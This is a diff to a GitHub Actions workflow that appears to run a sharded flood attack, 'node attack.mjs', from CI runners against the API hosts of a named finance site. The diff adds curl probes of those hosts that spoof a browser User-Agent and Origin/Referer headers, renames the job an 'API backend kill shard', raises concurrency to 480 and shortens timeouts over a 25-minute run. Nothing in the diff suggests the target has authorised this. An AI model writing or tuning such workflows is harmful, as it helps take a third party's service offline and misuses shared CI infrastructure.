@@ -25,11 +25,18 @@ jobs:
       - uses: actions/setup-node@v4
         with:
           node-version: 20
-      - name: Runner info
-        run: echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
-      - name: Run CF web-body kill shard ${{ matrix.shard }}
+      - name: Runner info + API host probes
+        run: |
+          echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          for u in "https://api.bitfifinance.com/health" "https://api.bitfifinance.com/public/landing-stats" "https://api.bitfi.finance/health" "https://bitfi-api.onrender.com/health"; do
+            echo "--- $u"
+            curl -sS -m 12 -L -o /tmp/hb -w 'code=%{http_code} t=%{time_total} size=%{size_download} final=%{url_effective}\n' -H "User-Agent: $UA" -H 'Accept: application/json, text/plain, */*' -H 'Accept-Language: en-US,en;q=0.9' -H 'Origin: https://bitfifinance.com' -H 'Referer: https://bitfifinance.com/' "$u" || true
+            head -c 140 /tmp/hb; echo
+          done
+      - name: Run API backend kill shard ${{ matrix.shard }}
         env:
           DURATION_MS: "1500000"
-          CONCURRENCY: "300"
-          TIMEOUT_MS: "8000"
+          CONCURRENCY: "480"
+          TIMEOUT_MS: "4500"
         run: node attack.mjs --shard ${{ matrix.shard }}
